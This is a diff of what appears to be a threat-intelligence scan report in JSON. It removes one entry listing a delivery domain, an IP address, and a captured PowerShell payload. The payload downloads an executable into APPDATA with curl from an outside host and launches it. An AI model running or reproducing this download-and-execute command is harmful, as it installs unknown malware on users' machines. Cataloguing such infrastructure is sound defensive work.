@@ -16703,29 +16703,5 @@
     ],
     "ReportId": "cmx443r740e5k0oml5c2gq4q5",
     "ScannedAt": "2026-12-01T03:03:05.376000+00:00"
-  },
-  {
-    "UrlDomain": "www.jefferson.edu.pl",
-    "DeliveryUrl": [
-      "woodland-furniture.com"
-    ],
-    "PayloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "IP": [
-      "185.238.74.149"
-    ],
-    "Related": [
-      {
-        "Value": "iture.com",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "ResolvedDownloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "ReportId": "cmx43ytie0e0l0omlok1sk4lg",
-    "ScannedAt": "2026-12-01T02:59:15.124000+00:00"
   }
 ]
